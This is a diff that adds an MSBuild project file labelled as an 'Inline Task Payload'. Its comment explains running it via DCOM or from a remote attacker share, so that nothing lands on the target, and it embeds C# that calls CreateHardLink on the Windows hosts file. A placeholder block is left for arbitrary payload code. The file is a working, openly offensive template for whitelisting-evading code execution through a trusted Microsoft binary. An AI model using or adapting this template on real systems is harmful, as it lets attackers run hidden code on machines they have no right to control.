@@ -1,0 +1,73 @@
+<!-- 
+  MSBuild Inline Task Payload
+  
+  Execute via DCOM:
+    MSBuild.exe payload.csproj
+    MSBuild.exe \\attacker\share\payload.csproj  (no file on target)
+  
+  This compiles and executes C# code inline without creating a separate DLL/EXE
+-->
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  
+  <!-- Default target -->
+  <Target Name="Run">
+    <HardlinkTask/>
+  </Target>
+  
+  <!-- Inline task definition -->
+  <UsingTask 
+    TaskName="HardlinkTask" 
+    TaskFactory="CodeTaskFactory" 
+    AssemblyFile="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    
+    <Task>
+      <!-- References needed -->
+      <Reference Include="System.Core"/>
+      
+      <!-- The actual C# code -->
+      <Code Type="Class" Language="cs">
+        <![CDATA[
+        using System;
+        using System.Runtime.InteropServices;
+        using Microsoft.Build.Framework;
+        using Microsoft.Build.Utilities;
+        
+        public class HardlinkTask : Task
+        {
+            // P/Invoke for CreateHardLink
+            [DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)]
+            static extern bool CreateHardLink(
+                string lpFileName,
+                string lpExistingFileName,
+                IntPtr lpSecurityAttributes
+            );
+            
+            public override bool Execute()
+            {
+                try
+                {
+                    // === PAYLOAD CODE HERE ===
+                    
+                    // Create hardlink
+                    string target = @"C:\Windows\System32\drivers\etc\hosts2";
+                    string source = @"C:\Windows\System32\drivers\etc\hosts";
+                    
+                    bool result = CreateHardLink(target, source, IntPtr.Zero);
+                    
+                    // Return true = success
+                    return true;
+                    
+                    // === END PAYLOAD CODE ===
+                }
+                catch
+                {
+                    return false;
+                }
+            }
+        }
+        ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+  
+</Project>
